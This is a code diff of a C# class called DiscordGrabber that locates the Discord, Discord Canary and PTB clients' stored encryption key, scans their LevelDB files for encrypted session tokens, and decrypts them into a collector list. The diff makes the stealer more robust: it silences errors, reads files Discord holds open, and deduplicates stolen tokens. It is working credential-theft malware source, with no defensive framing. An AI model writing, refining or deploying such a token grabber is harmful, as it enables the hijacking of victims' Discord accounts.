@@ -11,7 +11,7 @@ public static class DiscordGrabber
     public static void Extract()
     {
         string appData = Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData);
-        string[] clients = { "discord", "discordcanary", "discordptb" };
+        string[] clients = ["discord", "discordcanary", "discordptb"];
 
         foreach (var client in clients)
         {
@@ -19,7 +19,20 @@ public static class DiscordGrabber
             if (!File.Exists(localStatePath))
                 continue;
 
-            string json = File.ReadAllText(localStatePath);
+            string json;
+            try
+            {
+                json = File.ReadAllText(localStatePath);
+            }
+            catch (UnauthorizedAccessException)
+            {
+                continue;
+            }
+            catch (IOException)
+            {
+                continue;
+            }
+
             using JsonDocument doc = JsonDocument.Parse(json);
             string? encryptedKeyB64 = doc
                 .RootElement.GetProperty("os_crypt")
@@ -58,24 +71,46 @@ public static class DiscordGrabber
                 continue;
             }
 
-            foreach (
-                string file in Directory
+            IEnumerable<string> files;
+            try
+            {
+                files = Directory
                     .GetFiles(levelDbPath, "*.ldb")
                     .Concat(Directory.GetFiles(levelDbPath, "*.log"))
-                    .ToArray()
-            )
+                    .ToArray();
+            }
+            catch (UnauthorizedAccessException)
             {
-                byte[] content = [];
+                continue;
+            }
+            catch (IOException)
+            {
+                continue;
+            }
+
+            foreach (string file in files)
+            {
+                byte[] content;
 
                 try
                 {
-                    content = File.ReadAllBytes(file);
-                }
-                catch (IOException ex)
-                {
-                    Collector.DiscordErrors.Add(
-                        $"[CLIENT: {client}] IOException trace: {ex.Message}"
+                    // FileShare.ReadWrite — читаем даже если Discord держит файл открытым
+                    using var fs = new FileStream(
+                        file,
+                        FileMode.Open,
+                        FileAccess.Read,
+                        FileShare.ReadWrite
                     );
+                    using var ms = new MemoryStream();
+                    fs.CopyTo(ms);
+                    content = ms.ToArray();
+                }
+                catch (UnauthorizedAccessException)
+                {
+                    continue;
+                }
+                catch (IOException)
+                {
                     continue;
                 }
 
@@ -83,21 +118,15 @@ public static class DiscordGrabber
                 byte[] prefixBytes = Encoding.UTF8.GetBytes(prefix);
                 int index = IndexOf(content, prefixBytes);
                 if (index == -1)
-                {
                     continue;
-                }
 
                 int start = index + prefixBytes.Length;
                 int end = start;
                 while (end < content.Length && IsBase64Char(content[end]))
                     end++;
+
                 if (end - start < 10)
-                {
-                    Collector.DiscordErrors.Add(
-                        $"[CLIENT: {client}] Token parsed incorrect, token length smaller then 10"
-                    );
                     continue;
-                }
 
                 string encryptedPart = Encoding.UTF8.GetString(content, start, end - start);
 
@@ -108,26 +137,15 @@ public static class DiscordGrabber
                 }
                 catch (FormatException)
                 {
-                    Collector.DiscordErrors.Add(
-                        $"[CLIENT: {client}] Token conversion error from BASE64"
-                    );
                     continue;
                 }
 
                 if (encryptedBytes.Length < 3 + 12 + 16)
-                {
-                    Collector.DiscordErrors.Add(
-                        $"[CLIENT: {client}] Ecrypted token has incorrect length"
-                    );
                     continue;
-                }
 
                 string version = Encoding.ASCII.GetString(encryptedBytes, 0, 3);
                 if (version != "v10" && version != "v11")
-                {
-                    Collector.DiscordErrors.Add($"[CLIENT: {client}] DPAPI version is incorrect");
                     continue;
-                }
 
                 int offset = 3;
                 byte[] iv = new byte[12];
@@ -154,13 +172,12 @@ public static class DiscordGrabber
                 }
                 catch (AuthenticationTagMismatchException)
                 {
-                    Collector.DiscordErrors.Add(
-                        $"[CLIENT: {client}] Token decryption error, tag mismatch"
-                    );
                     continue;
                 }
 
-                Collector.DiscordTokens.Add(Encoding.UTF8.GetString(decrypted));
+                string token = Encoding.UTF8.GetString(decrypted);
+                if (!Collector.DiscordTokens.Contains(token))
+                    Collector.DiscordTokens.Add(token);
             }
         }
     }
